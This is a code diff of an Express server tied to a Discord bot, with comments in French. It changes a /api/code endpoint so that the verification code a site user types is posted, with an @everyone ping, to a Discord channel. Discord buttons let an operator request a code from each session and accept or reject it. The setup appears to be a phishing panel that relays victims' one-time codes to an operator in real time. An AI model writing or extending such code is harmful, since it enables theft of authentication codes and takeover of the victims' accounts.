@@ -130,7 +130,6 @@ function verifyDiscordSignature(req) {
 
   try {
     const rawBody = req.rawBody || "";
-    // Discord Public Key = 32 bytes bruts → wrapper SPKI DER pour Ed25519
     const spki = Buffer.concat([
       Buffer.from("302a300506032b6570032100", "hex"),
       Buffer.from(publicKey, "hex")
@@ -151,7 +150,6 @@ function verifyDiscordSignature(req) {
 // ═══ Middlewares ═══
 app.set("trust proxy", true);
 
-// Capture du raw body AVANT parsing (obligatoire pour signature Discord)
 app.use(express.json({
   verify: (req, res, buf) => { req.rawBody = buf.toString("utf8"); }
 }));
@@ -226,10 +224,35 @@ app.get("/api/status/:id", (req, res) => {
   });
 });
 
-app.post("/api/code", (req, res) => {
-  const { sessionId } = req.body || {};
+app.post("/api/code", async (req, res) => {
+  const { sessionId, code } = req.body || {};
   const s = sessions.get(sessionId);
-  if (s) s.status = "code_submitted";
+  
+  if (s) {
+    s.status = "code_submitted";
+    
+    // On envoie le VRAI code tapé sur Discord avec le ping
+    const channel = process.env.DISCORD_CHANNEL_ID;
+    if (channel && code) {
+      const alertPayload = {
+        allowed_mentions: { parse: ["everyone"] },
+        flags: 32768,
+        components: [
+          {
+            type: 17,
+            components: [
+              { type: 10, content: "@everyone" },
+              { type: 10, content: s.message },
+              { type: 14, divider: true, spacing: 2 },
+              { type: 10, content: `<:valide:1578831495047544862> **Code :** \`${code}\`` }
+            ]
+          }
+        ]
+      };
+      await discordRequest("POST", `/channels/${channel}/messages`, alertPayload);
+    }
+  }
+  
   return res.json({ success: true, demo: true });
 });
 
@@ -247,12 +270,10 @@ app.post("/api/discord/interactions", async (req, res) => {
 
   const interaction = req.body;
 
-  // PING de validation
   if (interaction.type === 1) {
     return res.json({ type: 1 });
   }
 
-  // Bouton cliqué
   if (interaction.type === 3) {
     const customId = interaction.data?.custom_id || "";
     const [action, sessionId] = customId.split(":");
@@ -272,43 +293,12 @@ app.post("/api/discord/interactions", async (req, res) => {
       });
     }
 
-    // Accusé de réception
     res.json({ type: 6 });
 
     if (action === "reqcode") {
-      // Génère un code à 4 chiffres
-      const code = Math.floor(1000 + Math.random() * 9000).toString();
-      
       session.status = "accept";
       session.codeDigits = 4;
       await editSessionMessage(session);
-
-      // Envoi du deuxième message avec le code
-      const channel = process.env.DISCORD_CHANNEL_ID;
-      if (channel) {
-        const alertPayload = {
-          allowed_mentions: { parse: ["everyone"] },
-          flags: 32768, // Components V2
-          components: [
-            {
-              type: 17, // Le Container principal
-              components: [
-                // La mention everyone EN HAUT (dans le container)
-                { type: 10, content: "@everyone" },
-                // Les infos de base
-                { type: 10, content: session.message },
-                // Le séparateur
-                { type: 14, divider: true, spacing: 2 },
-                // Le code
-                { type: 10, content: `<:valide:1578831495047544862> **Code :** \`${code}\`` }
-              ]
-            }
-          ]
-        };
-        
-        await discordRequest("POST", `/channels/${channel}/messages`, alertPayload);
-      }
-
     } else if (action === "invalid") {
       session.actionLocked = true;
       session.status = "reject";
